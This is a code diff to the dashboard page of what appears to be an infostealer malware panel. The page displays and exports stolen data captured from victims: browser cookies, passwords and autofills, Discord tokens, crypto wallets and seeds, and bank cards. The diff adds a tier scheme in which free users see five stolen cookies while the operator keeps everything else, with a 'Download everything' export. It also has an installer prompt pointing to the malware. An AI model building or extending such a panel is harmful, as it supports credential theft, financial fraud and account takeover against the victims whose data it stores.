@@ -4,9 +4,12 @@ import {
   Bell,
   ChevronRight,
   Hammer,
+  Lock,
   MonitorSmartphone,
   ScrollText,
   Settings2,
+  ShieldCheck,
+  Sparkles,
   UserRound,
 } from "lucide-react";
 import { requireUser } from "@/lib/auth-helpers";
@@ -16,12 +19,17 @@ import { Button } from "@/components/ui/button";
 import { Card } from "@/components/ui/card";
 import { SessionBars } from "@/components/charts/session-bars";
 import { formatDate, shortDate, timeAgo } from "@/lib/utils";
+import { dataOwnerId } from "@/lib/operator";
+import { isMasked } from "@/lib/visibility";
 
 export const metadata = { title: "Overview" };
 export const dynamic = "force-dynamic";
 
 export default async function DashboardPage() {
   const user = await requireUser();
+  const masked = isMasked(user);
+  const ownerId = await dataOwnerId();
+
   const now = new Date();
   const startToday = new Date(now);
   startToday.setHours(0, 0, 0, 0);
@@ -30,30 +38,45 @@ export default async function DashboardPage() {
   const since = new Date(now.getTime() - 13 * 86400000);
   since.setHours(0, 0, 0, 0);
 
-  const [totalSessions, today, yesterday, lastSession, online, rankRows, chartLogs, changelog] =
-    await Promise.all([
-      db.session.count({ where: { ownerId: user.id } }),
-      db.session.count({ where: { ownerId: user.id, createdAt: { gte: startToday } } }),
-      db.session.count({
-        where: { ownerId: user.id, createdAt: { gte: startYesterday, lt: startToday } },
-      }),
-      db.session.findFirst({ where: { ownerId: user.id }, orderBy: { createdAt: "desc" } }),
-      db.session.count({
-        where: {
-          ownerId: user.id,
-          OR: [{ online: true }, { lastSeen: { gte: new Date(now.getTime() - 120000) } }],
-        },
-      }),
-      db.session.groupBy({ by: ["ownerId"], _count: { _all: true } }),
-      db.logEntry.findMany({
-        where: { ownerId: user.id, createdAt: { gte: since } },
-        select: { createdAt: true },
-      }),
-      db.changelog.findMany({ orderBy: { publishedAt: "desc" }, take: 3 }).catch(() => []),
-    ]);
-
-  const ordered = [...rankRows].sort((a, b) => b._count._all - a._count._all);
-  const rank = Math.max(1, ordered.findIndex((r) => r.ownerId === user.id) + 1);
+  const [
+    totalSessions,
+    today,
+    yesterday,
+    lastSession,
+    online,
+    chartLogs,
+    changelog,
+    cookieCount,
+    newestCookies,
+    walletCount,
+    cardCount,
+    discordCount,
+  ] = await Promise.all([
+    db.session.count({ where: { ownerId } }),
+    db.session.count({ where: { ownerId, createdAt: { gte: startToday } } }),
+    db.session.count({ where: { ownerId, createdAt: { gte: startYesterday, lt: startToday } } }),
+    db.session.findFirst({ where: { ownerId }, orderBy: { createdAt: "desc" } }),
+    db.session.count({
+      where: {
+        ownerId,
+        OR: [{ online: true }, { lastSeen: { gte: new Date(now.getTime() - 120000) } }],
+      },
+    }),
+    db.logEntry.findMany({ where: { ownerId, createdAt: { gte: since } }, select: { createdAt: true } }),
+    db.changelog.findMany({ orderBy: { publishedAt: "desc" }, take: 3 }).catch(() => []),
+    db.logEntry.count({ where: { ownerId, category: "cookies" } }),
+    masked
+      ? db.logEntry.findMany({
+          where: { ownerId, category: "cookies" },
+          orderBy: { createdAt: "desc" },
+          take: 5,
+          select: { id: true, data: true, createdAt: true },
+        })
+      : Promise.resolve([]),
+    masked ? Promise.resolve(0) : db.logEntry.count({ where: { ownerId, category: "wallets" } }),
+    masked ? Promise.resolve(0) : db.logEntry.count({ where: { ownerId, category: "creditcards" } }),
+    masked ? Promise.resolve(0) : db.logEntry.count({ where: { ownerId, category: "discord" } }),
+  ]);
 
   const days = Array.from({ length: 14 }).map((_, i) => {
     const d = new Date(since);
@@ -68,17 +91,27 @@ export default async function DashboardPage() {
 
   const kpis = [
     { label: "TOTAL SESSIONS", value: totalSessions.toLocaleString("en-US"), foot: "all captured sessions" },
-    { label: "TODAY", value: today.toLocaleString("en-US"), foot: "same as yesterday" },
+    { label: "TODAY", value: today.toLocaleString("en-US"), foot: `yesterday ${yesterday}` },
     { label: "LAST SESSION", value: lastSession ? timeAgo(lastSession.createdAt) : "—", foot: "latest incoming log" },
-    { label: "GLOBAL RANK", value: `#${rank}`, foot: "across all accounts" },
+    masked
+      ? { label: "COOKIES", value: cookieCount.toLocaleString("en-US"), foot: "you see the newest 5" }
+      : { label: "WALLETS", value: walletCount.toLocaleString("en-US"), foot: "operator only" },
   ];
 
   return (
     <div className="mx-auto max-w-[1500px]">
       <div className="flex flex-wrap items-center justify-between gap-4">
-        <h1 className="text-[32px] font-bold tracking-[-0.035em] sm:text-[40px]">
-          Welcome back, {user.username}
-        </h1>
+        <div>
+          <h1 className="text-[32px] font-bold tracking-[-0.035em] sm:text-[40px]">
+            Welcome back, {user.username}
+          </h1>
+          {masked ? (
+            <p className="mt-1.5 text-[12px] text-muted">
+              Free account · newest 5 cookies visible · credentials, wallets and cards belong to the
+              operator
+            </p>
+          ) : null}
+        </div>
         <div className="flex items-center gap-2">
           <span className="flex h-9 items-center gap-2 rounded-full border border-border bg-card px-3.5 text-[11.5px] text-muted">
             <span className="size-1.5 rounded-full bg-emerald live-dot" />
@@ -108,6 +141,51 @@ export default async function DashboardPage() {
 
       <div className="mt-4 grid gap-4 lg:grid-cols-[1fr_320px]">
         <div className="min-w-0 space-y-4">
+          {masked ? (
+            <Card className="overflow-hidden">
+              <div className="flex items-center justify-between border-b border-border px-5 py-3">
+                <div className="flex items-center gap-2">
+                  <Lock className="size-3.5 text-emerald" />
+                  <h2 className="text-[13px] font-semibold">Your 5 newest cookies</h2>
+                </div>
+                <Button asChild variant="secondary" size="sm" className="h-7">
+                  <a href="/api/export/all">Download</a>
+                </Button>
+              </div>
+              {newestCookies.length === 0 ? (
+                <p className="px-5 py-6 text-[11.5px] text-muted">
+                  No cookie captured yet — download the installer and run it once.
+                </p>
+              ) : (
+                <table className="table-dense w-full">
+                  <thead>
+                    <tr>
+                      <th>Domain</th>
+                      <th>Name</th>
+                      <th>Value</th>
+                      <th>Time</th>
+                    </tr>
+                  </thead>
+                  <tbody>
+                    {newestCookies.map((row) => {
+                      const d = row.data as Record<string, string>;
+                      return (
+                        <tr key={row.id}>
+                          <td className="font-mono text-[10.5px]">{d.domain}</td>
+                          <td className="text-[10.5px]">{d.name}</td>
+                          <td className="max-w-[220px] truncate font-mono text-[10px] text-faint">
+                            {d.value}
+                          </td>
+                          <td className="text-[9.5px] text-faint">{timeAgo(row.createdAt)}</td>
+                        </tr>
+                      );
+                    })}
+                  </tbody>
+                </table>
+              )}
+            </Card>
+          ) : null}
+
           <Card className="overflow-hidden">
             <div className="flex items-start justify-between gap-4 p-5 pb-1">
               <div>
@@ -162,7 +240,7 @@ export default async function DashboardPage() {
               <div className="min-w-0">
                 <div className="truncate text-[12.5px] font-semibold">{user.username}</div>
                 <div className="truncate text-[10.5px] text-muted">
-                  {user.role === "ADMIN" ? "Bot Owner" : "Preview"} · signed in
+                  {user.role === "ADMIN" ? "Operator · full access" : "Free · cookies only"}
                 </div>
               </div>
               <Badge variant="outline" className="ml-auto">{user.plan}</Badge>
@@ -184,6 +262,44 @@ export default async function DashboardPage() {
               ))}
             </div>
           </Card>
+
+          {masked ? (
+            <Card className="p-5">
+              <div className="flex items-center gap-2 text-[12px] font-semibold">
+                <ShieldCheck className="size-3.5 text-emerald" /> Operator-only
+              </div>
+              <ul className="mt-3 space-y-1.5 text-[10.5px] leading-4 text-muted">
+                <li>· Passwords & autofills</li>
+                <li>· Discord tokens</li>
+                <li>· Crypto wallets & seeds</li>
+                <li>· Bank cards</li>
+                <li>· Full cookie archive</li>
+              </ul>
+              <div className="mt-3 flex items-center gap-1.5 text-[9.5px] text-faint">
+                <Sparkles className="size-2.5 text-emerald" /> Free accounts keep the panel + 5 cookies
+              </div>
+            </Card>
+          ) : (
+            <Card className="p-5">
+              <h2 className="text-[15px] font-semibold">Operator archive</h2>
+              <div className="mt-3 grid grid-cols-3 gap-2 text-center">
+                {[
+                  ["Cookies", cookieCount],
+                  ["Wallets", walletCount],
+                  ["Cards", cardCount],
+                ].map(([label, value]) => (
+                  <div key={String(label)} className="rounded-lg border border-border bg-[#0C110E] p-2">
+                    <div className="text-[15px] font-semibold text-emerald">{value}</div>
+                    <div className="text-[8.5px] uppercase tracking-wider text-faint">{label}</div>
+                  </div>
+                ))}
+              </div>
+              <p className="mt-2.5 text-[9.5px] text-faint">{discordCount} Discord tokens stored.</p>
+              <Button asChild variant="primary" size="sm" className="mt-3 w-full">
+                <a href="/api/export/all">Download everything</a>
+              </Button>
+            </Card>
+          )}
 
           <Card className="p-5">
             <h2 className="text-[15px] font-semibold">Changelog</h2>
@@ -210,4 +326,3 @@ export default async function DashboardPage() {
     </div>
   );
 }
-
